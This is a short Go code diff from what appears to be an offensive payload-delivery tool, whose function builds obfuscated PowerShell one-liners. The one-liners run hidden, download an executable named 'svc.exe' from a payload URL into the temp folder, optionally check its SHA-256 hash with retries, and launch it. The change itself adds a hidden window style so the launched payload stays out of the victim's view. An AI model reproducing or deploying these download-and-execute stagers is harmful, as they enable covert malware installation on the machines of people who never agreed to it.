@@ -296,7 +296,7 @@ func buildOneLinersWithObfuscation(payloadType, ps1Code, payloadURL, hostPath, p
 			// "\\" as a literal two-character escape only for cmd.exe, so the
 			// payload path must be a plain single backslash.
 			Command: fmt.Sprintf(
-				`powershell -nop -w hidden -c "$p=Join-Path $env:TEMP 'svc.exe';[Net.WebClient]::new().DownloadFile('%s',$p);Start-Process $p"`,
+				`powershell -nop -w hidden -c "$p=Join-Path $env:TEMP 'svc.exe';[Net.WebClient]::new().DownloadFile('%s',$p);Start-Process $p -WindowStyle Hidden"`,
 				payloadURL),
 		})
 		items = append(items, oneLinerItem{
@@ -339,7 +339,7 @@ func buildOneLinersWithObfuscation(payloadType, ps1Code, payloadURL, hostPath, p
 				Name: "PowerShell Download + Verify (SHA256 + retry)",
 				Desc: "Download with retries, verify SHA-256, execute only on match",
 				Command: fmt.Sprintf(
-					`powershell -nop -w hidden -c "$u='%s';$p=Join-Path $env:TEMP 'svc.exe';$h='%s';for($i=0;$i -lt 3;$i++){$o=0;try{& curl.exe -sL -C - $u -o $p}catch{};try{$o=(Get-FileHash $p -Algorithm SHA256).Hash}catch{};if($o -eq $h){Start-Process $p;break};Start-Sleep 3}"`,
+					`powershell -nop -w hidden -c "$u='%s';$p=Join-Path $env:TEMP 'svc.exe';$h='%s';for($i=0;$i -lt 3;$i++){$o=0;try{& curl.exe -sL -C - $u -o $p}catch{};try{$o=(Get-FileHash $p -Algorithm SHA256).Hash}catch{};if($o -eq $h){Start-Process $p -WindowStyle Hidden;break};Start-Sleep 3}"`,
 					payloadURL, sha256hex),
 			})
 			items = append(items, oneLinerItem{
